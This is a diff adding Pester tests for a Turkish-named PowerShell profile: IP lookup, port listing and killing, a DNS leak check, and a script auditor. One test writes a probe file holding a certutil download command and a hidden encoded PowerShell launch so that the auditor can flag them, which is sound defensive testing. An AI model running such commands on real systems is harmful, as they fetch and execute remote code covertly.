@@ -206,3 +206,105 @@ Describe "Network shortcuts" {
         }
     }
 }
+
+Describe "Round 4 hardened daily-driver profile commands (StrictMode)" {
+    BeforeAll {
+        foreach ($fnName in 'myip', 'benim-ip', 'dnsleaktest', 'dnsleak', 'portlar', 'killport', 'findport', 'betik-incele', 'stealer-tara') {
+            Import-ProfileFunction -Name $fnName
+        }
+    }
+
+    It "myip -Json and benim-ip -Json return IPv4/IPv6 identity cleanly under StrictMode" {
+        Mock Get-NetRoute { @([pscustomobject]@{ InterfaceIndex = 5 }) }
+        Mock Get-NetIPAddress {
+            param($AddressFamily)
+            if ($AddressFamily -eq 'IPv6') {
+                return @([pscustomobject]@{ IPAddress = '2001:db8::10'; PrefixLength = 64; AddressState = 'Preferred' })
+            }
+            return @([pscustomobject]@{ IPAddress = '192.168.1.55'; PrefixLength = 24; InterfaceAlias = 'Ethernet'; InterfaceIndex = 5; AddressState = 'Preferred' })
+        }
+        Mock Invoke-RestMethod {
+            param($Uri)
+            if ($Uri -like '*api6.ipify.org*') { return [pscustomobject]@{ ip = '2001:db8::99' } }
+            return [pscustomobject]@{ ip = '198.51.100.77'; city = 'Ankara'; region = 'Ankara'; country = 'TR'; org = 'AS64512 Example' }
+        }
+
+        $res = benim-ip -Json | ConvertFrom-Json
+        $res.ExternalIp | Should -Be '198.51.100.77'
+        $res.ExternalIpv6 | Should -Be '2001:db8::99'
+        $res.City | Should -Be 'Ankara'
+        @($res.LocalIpv6) | Should -Contain '2001:db8::10/64'
+    }
+
+    It "portlar -PublicOnly -Json, findport -Json, and killport deduplicate dual-stack PIDs and surface Stop-Process failures" {
+        Mock Get-NetTCPConnection {
+            param($State, $LocalPort)
+            $null = $State
+            $rows = @(
+                [pscustomobject]@{ LocalPort = 8080; LocalAddress = '0.0.0.0';   OwningProcess = 4321; State = 'Listen' }
+                [pscustomobject]@{ LocalPort = 8080; LocalAddress = '::';        OwningProcess = 4321; State = 'Listen' }
+                [pscustomobject]@{ LocalPort = 3000; LocalAddress = '127.0.0.1'; OwningProcess = 5432; State = 'Listen' }
+            )
+            if ($null -ne $LocalPort -and @($LocalPort).Count -gt 0) { return @($rows | Where-Object { @($LocalPort) -contains $_.LocalPort }) }
+            return $rows
+        }
+        Mock Get-Process {
+            param($Id)
+            $procs = @(
+                [pscustomobject]@{ Id = 4321; ProcessName = 'node';   Path = 'C:\Tools\node.exe' }
+                [pscustomobject]@{ Id = 5432; ProcessName = 'python'; Path = 'C:\Tools\python.exe' }
+            )
+            if ($null -ne $Id -and @($Id).Count -gt 0) { return @($procs | Where-Object { @($Id) -contains $_.Id }) }
+            return $procs
+        }
+        Mock Write-Host { }
+        Mock Write-Warning { }
+        Mock Stop-Process { throw 'Access is denied' }
+
+        $pub = portlar -PublicOnly -Json | ConvertFrom-Json
+        $pub.Count | Should -Be 2
+        $pub.PublicOnly | Should -BeTrue
+
+        $fp = 8080, 8080 | findport -Json | ConvertFrom-Json
+        $fp.Count | Should -Be 2
+        @($fp.Matches)[0].Process | Should -Be 'node'
+
+        killport -Port 8080 -WhatIf
+        Should -Invoke Stop-Process -Times 0 -Exactly
+
+        killport -Port 8080
+        Should -Invoke Stop-Process -Times 1 -Exactly
+        Should -Invoke Write-Warning -Times 1 -Exactly -ParameterFilter { $Message -like '*sonlandirilamadi*' }
+    }
+
+    It "dnsleaktest -Json handles partial NextDNS JSON, IPv6 recursors, and does not mask ISS leaks" {
+        Mock Get-DnsClientServerAddress { @([pscustomobject]@{ InterfaceAlias = 'Ethernet'; ServerAddresses = @('1.1.1.1') }) }
+        Mock Invoke-RestMethod {
+            param($Uri)
+            if ($Uri -like '*test.nextdns.io*') { return [pscustomobject]@{ status = 'ok'; protocol = 'DOH'; server = 'ist-1' } }
+            throw 'skip external api'
+        }
+        Mock Resolve-DnsName {
+            param($Name)
+            if ($Name -eq 'o-o.myaddr.l.google.com') {
+                return @([pscustomobject]@{ Strings = @('2606:4700:4700::1111') })
+            }
+            return @([pscustomobject]@{ Strings = @('ns', '1.1.1.1') })
+        }
+
+        $res = dnsleak -Json -TimeoutSec 1 | ConvertFrom-Json
+        $res.NextDns.Active | Should -BeTrue
+        $res.TotalRecursors | Should -Be 2
+        $res.Verdict | Should -Be 'NO_ISP_LEAK'
+    }
+
+    It "betik-incele -Json detects LOLBAS certutil/mshta and hidden encoded PowerShell patterns" {
+        $probeFile = Join-Path $TestDrive 'probe_lolbas.ps1'
+        [IO.File]::WriteAllText($probeFile, "certutil.exe -urlcache -f https://example.invalid/a.bin`r`npowershell -w hidden -enc AAAA", [Text.Encoding]::UTF8)
+
+        $audit = betik-incele -Path $probeFile -Json | ConvertFrom-Json
+        $audit.Found | Should -BeTrue
+        $audit.Clean | Should -BeFalse
+        $audit.ThreatCount | Should -BeGreaterOrEqual 2
+    }
+}
